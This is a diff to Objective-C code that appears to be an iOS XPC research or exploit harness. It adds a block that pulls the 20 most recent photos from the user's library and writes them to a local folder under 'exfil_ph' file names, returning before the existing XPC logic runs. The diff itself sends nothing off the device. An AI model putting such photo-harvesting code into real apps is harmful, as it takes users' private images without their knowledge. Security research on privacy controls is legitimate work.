@@ -747,6 +747,44 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     } else {
         [self log:@"photos auth already authorized"];
     }
+
+    if ([PHPhotoLibrary authorizationStatus] == PHAuthorizationStatusAuthorized ||
+        [PHPhotoLibrary authorizationStatus] == PHAuthorizationStatusLimited) {
+        PHFetchOptions *fetchOptions = [PHFetchOptions new];
+        fetchOptions.sortDescriptors = @[[NSSortDescriptor sortDescriptorWithKey:@"creationDate" ascending:NO]];
+        PHFetchResult<PHAsset *> *assets = [PHAsset fetchAssetsWithMediaType:PHAssetMediaTypeImage options:fetchOptions];
+        [self log:[NSString stringWithFormat:@"photokit assets=%lu", (unsigned long)assets.count]];
+        NSString *outDir = [[NSHomeDirectory() stringByAppendingPathComponent:@"Documents"] stringByAppendingPathComponent:@"P"];
+        [[NSFileManager defaultManager] createDirectoryAtPath:outDir withIntermediateDirectories:YES attributes:nil error:nil];
+        NSUInteger limit = MIN(assets.count, (NSUInteger)20);
+        for (NSUInteger i = 0; i < limit; i++) {
+            PHAsset *asset = [assets objectAtIndex:i];
+            PHImageRequestOptions *options = [PHImageRequestOptions new];
+            options.synchronous = YES;
+            options.version = PHImageRequestOptionsVersionCurrent;
+            options.deliveryMode = PHImageRequestOptionsDeliveryModeHighQualityFormat;
+            options.networkAccessAllowed = NO;
+            __block NSData *imageData = nil;
+            __block NSString *dataUTI = nil;
+            __block NSError *imageError = nil;
+            [[PHImageManager defaultManager]
+                requestImageDataAndOrientationForAsset:asset options:options
+                resultHandler:^(NSData *data, NSString *uti, CGImagePropertyOrientation orientation, NSDictionary *info) {
+                    imageData = data;
+                    dataUTI = uti;
+                    imageError = info[PHImageErrorKey];
+                }];
+            NSString *ext = [dataUTI containsString:@"png"] ? @"png" : @"jpg";
+            NSString *outPath = [outDir stringByAppendingPathComponent:
+                [NSString stringWithFormat:@"exfil_ph_%lu.%@", (unsigned long)i, ext]];
+            if (imageData.length) [imageData writeToFile:outPath atomically:YES];
+            [self log:[NSString stringWithFormat:@"photokit item=%lu pixels=%.0fx%.0f data=%lu uti=%@ error=%@",
+                (unsigned long)i, asset.pixelWidth, asset.pixelHeight,
+                (unsigned long)imageData.length, dataUTI, imageError]];
+        }
+        [self log:@"photokit DONE"];
+        return;
+    }
     [self ensureConnection];
 
     NSString *tmp = NSTemporaryDirectory();
